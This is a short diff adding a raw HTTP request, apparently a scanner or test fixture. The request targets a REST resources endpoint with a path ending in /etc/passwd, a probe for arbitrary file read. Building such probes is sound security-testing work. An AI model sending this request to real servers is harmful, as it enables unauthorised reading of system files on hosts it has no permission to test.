@@ -1,0 +1,2 @@
+GET /rest/f/api/resources/f96956469e7be39d/etc/passwd?override=false HTTP/1.1
+Host:
